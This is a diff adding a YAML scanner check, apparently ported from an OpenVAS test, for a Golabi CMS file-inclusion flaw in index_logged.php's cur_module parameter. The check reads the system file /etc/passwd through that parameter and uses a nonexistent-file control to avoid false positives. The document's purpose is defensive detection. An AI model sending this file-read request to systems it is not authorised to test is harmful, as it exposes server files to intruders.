@@ -1,0 +1,119 @@
+# Golabi CMS Templates/default/index_logged.php cur_module file inclusion (no CVE)
+#
+# index_logged.php includes the file named in the cur_module parameter, so
+# index_logged.php?main_loaded=1&cur_module=/etc/passwd shows the file (or an include() warning that names it).
+#
+# Detection (QoD 75): index_logged.php must answer 200, and the request with cur_module=/etc/passwd must return a
+# passwd entry or a PHP warning naming include(/etc/passwd). Control: the same request for a file that cannot exist
+# must show neither, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_golabi_rfi_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control and a read-only proof (no remote file is included).
+uid: e0b7a5b3-1dee-4460-927e-091d633df649
+name: "Golabi CMS index_logged.php cur_module file inclusion"
+description: |
+  Golabi CMS includes the file named in the cur_module parameter of Templates/default/index_logged.php without
+  sanitising it, which lets anyone read local files, or include remote ones when allow_url_include is on.
+
+  This check requests index_logged.php under /cms, /golabi and the web root, then sets cur_module to /etc/passwd and
+  reports the CMS when the reply holds a passwd entry or the PHP warning for include(/etc/passwd). The same request
+  for a file that cannot exist must show neither, so catch-all servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [golabi, cms, lfi, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/cms", "/golabi", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/Templates/default/index_logged.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200"
+    path: "{{dir}}/Templates/default/index_logged.php?main_loaded=1&cur_module=/etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.body) == "string" { r.body } else { "" };
+      #{ ok: page.status == 200 && r.status == 200 && (ereg("root:.*:0:[01]:", b) || ereg("include\\(/etc/passwd\\).*failed to open stream", b)) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/Templates/default/index_logged.php?main_loaded=1&cur_module=/etc/{{g.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("root:.*:0:[01]:", b) && !ereg("include\\(/etc/passwd\\)", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Golabi CMS index_logged.php cur_module file inclusion"
+        description: "The cur_module parameter of Templates/default/index_logged.php with /etc/passwd returned a passwd entry or an include() warning for that file, while the same request for a file that does not exist did not."
+        remediation: "Replace Golabi CMS, which has no vendor fix, or block direct access to the Templates/ directory and disable allow_url_include and allow_url_fopen."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/Templates/default/index_logged.php?main_loaded=1&cur_module=/etc/passwd included the file"
+      stop: true
